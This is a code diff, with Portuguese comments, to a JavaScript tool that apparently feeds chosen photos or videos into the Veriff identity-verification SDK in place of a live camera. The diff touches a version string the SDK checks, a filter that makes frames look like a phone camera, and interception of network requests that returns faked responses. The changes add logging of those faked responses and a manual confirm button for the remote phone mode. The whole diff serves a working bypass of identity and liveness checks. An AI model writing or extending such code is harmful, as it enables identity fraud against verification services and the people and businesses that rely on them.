@@ -105,7 +105,7 @@
      pública (FluxoDigital.version) leem todos daqui. Antes eram três strings
      soltas ('3.0.0', '3.14.2', '2.0.0') e o SDK do Veriff compara exatamente
      essa string para decidir se a sessão avança. */
-  const FD_VERSION = '3.9.3';
+  const FD_VERSION = '3.10.0';
 
   /* Filtro sutil de "câmera de celular" — aparência natural no quadro enviado. */
   const FILTRO_NATURAL = 'contrast(1.03) saturate(1.04)';
@@ -1005,7 +1005,9 @@
         tipo: tipo, metodo: metodo, url: String(url).slice(0, 140),
         regra: regra ? regra.nome : 'genérica', em: Date.now(), silencioso: silencioso,
         status: meta.status != null ? meta.status : 200,
-        payload: meta.payload || 'json'
+        payload: meta.payload || 'json',
+        resp: meta.resp || null,
+        etapa: FluxoEstado.etapa
       });
       if (this.registros.length > 160) this.registros.shift();
       if (this.onchange) this.onchange();
@@ -1019,7 +1021,7 @@
       this.registros.push({
         tipo: 'passagem', metodo: metodo, url: u.slice(0, 140),
         regra: 'direto (não interceptado)', em: Date.now(), silencioso: false,
-        status: 0, payload: '—'
+        status: 0, payload: '—', resp: null, etapa: FluxoEstado.etapa
       });
       if (this.registros.length > 160) this.registros.shift();
       if (this.onchange) this.onchange();
@@ -1179,7 +1181,11 @@
                 status: bruto.code || 200,
                 url: url
               });
-              Rede.registrar('fetch', metodo, url, regra, { status: bruto.code || 200, payload: ehFigura ? 'image/jpeg' : 'json' });
+              Rede.registrar('fetch', metodo, url, regra, {
+                status: bruto.code || 200,
+                payload: ehFigura ? 'image/jpeg' : 'json',
+                resp: ehFigura ? 'image/jpeg · bytes' : String(JSON.stringify(bruto)).slice(0, 160)
+              });
               if (sinal && sinal.removeEventListener) sinal.removeEventListener('abort', abortar);
               resolver(resposta);
             })
@@ -1262,7 +1268,7 @@
       const cab = 'content-type: ' + mime + '\r\nx-fluxo-digital: 1\r\nx-fd-status: ' + status + '\r\n';
       info.falsa = true;
       info.cab = cab;
-      Rede.registrar('xhr', info.metodo, info.url, regra, { status: status, payload: mime.split(';')[0] });
+      Rede.registrar('xhr', info.metodo, info.url, regra, { status: status, payload: mime.split(';')[0], resp: String(texto).slice(0, 160) });
 
       const disparar = function (alvo, tipo, extra) {
         let ev = null;
@@ -1925,22 +1931,42 @@
     const mostrarPainel = () => { painel.raiz.classList.remove('fd-oculto'); };
     let seletorRemoto = null;
     const ocultarSeletor = () => { if (seletorRemoto) seletorRemoto.classList.add('fd-oculto'); };
+    const mostrarConfirmar = () => {
+      if (!seletorRemoto) return;
+      const bE = seletorRemoto.querySelector('[data-fd-escolher]');
+      const bC = seletorRemoto.querySelector('[data-fd-confirmar]');
+      const bT = seletorRemoto.querySelector('[data-fd-trocar]');
+      const tit = seletorRemoto.querySelector('.fd-sel-titulo');
+      if (bE) bE.style.display = 'none';
+      if (bC) bC.style.display = '';
+      if (bT) bT.style.display = '';
+      if (tit) tit.textContent = 'Mídia pronta — ajuste no PC ou confirme aqui';
+    };
     if (modoRemoto) {
       /* celular: só um seletor mínimo — o painel completo fica só no PC */
       ocultarPainel();
       const sel = doc.createElement('div');
       sel.className = 'fd-sel';
       sel.setAttribute('data-fd-own', '1');
-      /* input de arquivo PRÓPRIO do seletor: não depende do painel oculto */
       sel.innerHTML = '<div class="fd-sel-titulo">Enviar foto ou vídeo</div>' +
-                      '<button class="fd-btn primario" type="button">📷 Escolher foto ou vídeo</button>' +
+                      '<div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;justify-content:center">' +
+                      '<button class="fd-btn primario" data-fd-escolher type="button">📷 Escolher foto ou vídeo</button>' +
+                      '<button class="fd-btn primario" data-fd-confirmar type="button" style="display:none">✅ Confirmar envio</button>' +
+                      '<button class="fd-btn" data-fd-trocar type="button" style="display:none">↺ Trocar</button>' +
+                      '</div>' +
                       '<input type="file" accept="image/*,video/*" style="display:none">';
       doc.body.appendChild(sel);
       const inpSel = sel.querySelector('input[type=file]');
-      sel.querySelector('button').addEventListener('click', () => {
+      sel.querySelector('[data-fd-escolher]').addEventListener('click', () => {
         if (inpSel) inpSel.click();
       });
-      /* ao escolher a mídia, o seletor some automaticamente (ocultarSeletor em usarArquivo) */
+      sel.querySelector('[data-fd-trocar]').addEventListener('click', () => {
+        if (inpSel) inpSel.click();
+      });
+      sel.querySelector('[data-fd-confirmar]').addEventListener('click', () => {
+        log('👆 confirmação manual no celular — enviando…');
+        enviar().catch(function (er) { log('❌ envio manual falhou: ' + ((er && er.message) || er)); });
+      });
       inpSel.addEventListener('change', (e) => {
         const f = e.target.files && e.target.files[0];
         if (f) usarArquivo(f);
@@ -2183,7 +2209,8 @@
         aplicarZoom(1);
         js.centro();
         if (modoRemoto && CONFIG.remotoOcultarPainel) ocultarPainel();
-        ocultarSeletor();
+        mostrarConfirmar();
+        log('✅ mídia pronta — aguardando confirmação. Confirme no botão do SDK na tela do celular ou em "Enviar (celular)" no gerenciador do PC.');
 
         // Perfil automático estilo câmera frontal de celular (ex.: iPhone XS):
         // encaixa a saída num perfil de smartphone assim que a mídia entra
@@ -2925,6 +2952,7 @@
         alvoSDK: Injetor.ultimoAlvo ? (Injetor.ultimoAlvo.id || Injetor.ultimoAlvo.getAttribute('data-testid') || 'video') : null,
         redeResumo: { interceptados: Rede.interceptados, passagens: Rede.passagens, telemetrias: Rede.silenciosos },
         rede: Rede.registros.slice(-120),
+        eventos: DiagnosticoPro.eventos.slice(-120),
         thumbnail: thumbnailRemoto(),
         logs: historicoLog.slice(-400)
       });
